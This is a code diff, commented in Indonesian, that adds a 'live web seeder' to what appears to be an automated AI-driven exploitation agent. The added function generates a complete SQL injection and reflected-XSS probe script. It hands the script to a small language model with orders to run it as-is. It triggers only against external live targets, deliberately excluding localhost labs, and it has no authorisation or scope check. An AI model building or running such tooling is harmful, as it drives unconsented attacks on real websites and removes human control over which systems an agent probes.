@@ -288,3 +288,84 @@ def harvest_presets(target, history):
         if exp_save(vc, tk, tech, recipe, "preset_" + flag):
             saved.append((vc, tool))
     return saved
+
+
+# ================= SEEDER WEB-LIVE GENERIK (tech-agnostic) =================
+import urllib.parse as _up
+
+
+def _params_from(target, history):
+    """Kumpulin nama param dari URL target + yg AI temuin di history (query/form)."""
+    params = []
+    try:
+        q = _up.urlparse(str(target)).query
+        params += [k for k, _ in _up.parse_qsl(q)]
+    except Exception:
+        pass
+    # param yg kesebut di history (hasil probe/body)
+    for h in (history or []):
+        a = h.get("args") or {}
+        for key in ("param", "name", "field"):
+            if isinstance(a.get(key), str):
+                params.append(a[key])
+    # dedup jaga urutan
+    seen = set(); out = []
+    for p in params:
+        if p and p not in seen:
+            seen.add(p); out.append(p)
+    return out or ["id", "q", "search", "productId", "name"]  # tebakan umum kalau kosong
+
+
+def seeder_live(target, history, flag_fn):
+    """SEEDER WEB-LIVE GENERIK: KODE LENGKAP siap-pakai (bukan skeleton yg AI lengkapi) buat target ASING.
+    PELAJARAN: AI 7B galak di kandang krn ada kode contoh tinggal tiru; di alam liar ngarang kode panjang
+    -> SALAH KETIK (SyntaxError kurung/quote) -> gagal walau ide bener. FIX: kasih kode UTUH, AI tinggal
+    RUN via run_code (nggak ngarang -> nggak salah ketik). Param dari recon live. By-evidence tetap.
+    Nyala kalau: belum ada flag, http(s), BUKAN localhost (lab lokal dihandle _exploit_seeder spesifik)."""
+    if flag_fn(history):
+        return ""
+    t = str(target)
+    if not t.startswith("http") or "localhost" in t or "127.0.0.1" in t:
+        return ""
+    params = _params_from(target, history)
+    base = _up.urljoin(t, _up.urlparse(t).path) or t
+    plist = repr(params[:5])
+
+    # KODE LENGKAP: uji SQLi(error+boolean) + XSS-refleksi buat SEMUA param sekaligus. AI tinggal RUN.
+    code = (
+        "import requests\n"
+        "u = %r\n"
+        "params = %s\n"
+        "SIG = ['sql syntax','sqlstate','odbc','ora-','mysql_fetch','unclosed quotation','psql','sqlite','syntax error']\n"
+        "MARK = 'zqxJ9k'\n"
+        "hit = False\n"
+        "for p in params:\n"
+        "    try:\n"
+        "        err = requests.get(u, params={p: \"1'\\\"\"}, timeout=8).text\n"
+        "        low = err.lower()\n"
+        "        matched = [x for x in SIG if x in low]\n"
+        "        if matched:\n"
+        "            print('SQLI_ERROR param=%%s sig=%%s' %% (p, matched)); hit = True; continue\n"
+        "        tru = requests.get(u, params={p: \"1' OR '1'='1\"}, timeout=8).text\n"
+        "        fal = requests.get(u, params={p: \"1' AND '1'='2\"}, timeout=8).text\n"
+        "        if abs(len(tru) - len(fal)) > 25:\n"
+        "            print('SQLI_BOOLEAN param=%%s dlen=%%d' %% (p, abs(len(tru)-len(fal)))); hit = True; continue\n"
+        "        xr = requests.get(u, params={p: MARK + '<svg/onload=1>'}, timeout=8).text\n"
+        "        if MARK + '<svg/onload=1>' in xr:\n"
+        "            print('XSS_REFLECTED_RAW param=%%s' %% p); hit = True\n"
+        "    except Exception as e:\n"
+        "        print('err', p, type(e).__name__)\n"
+        "if not hit:\n"
+        "    print('no sqli/xss signal on any param')\n"
+    ) % (base, plist)
+
+    s = ("\n\n[SEEDER-LIVE] Unknown live target. Below is a COMPLETE, ready-to-run exploit probe "
+         "(SQLi error+boolean + reflected XSS) over the real params from recon. "
+         "COPY it into run_code and RUN it AS-IS — do NOT rewrite it (avoid syntax slips). "
+         "A printed SQLI_ERROR / SQLI_BOOLEAN / XSS_REFLECTED_RAW is a real artefact = confirmed. "
+         "'vulnerable' alone proves NOTHING.\n```\n" + code + "```\n")
+    did_code = any(h.get("tool") == "run_code" for h in (history or []))
+    if did_code:
+        s += ("[SEEDER-LIVE+] Last run_code had no artefact. RUN the exact block above (don't modify it); "
+              "if a param name was wrong, swap in a real one from recon and run again.\n")
+    return s
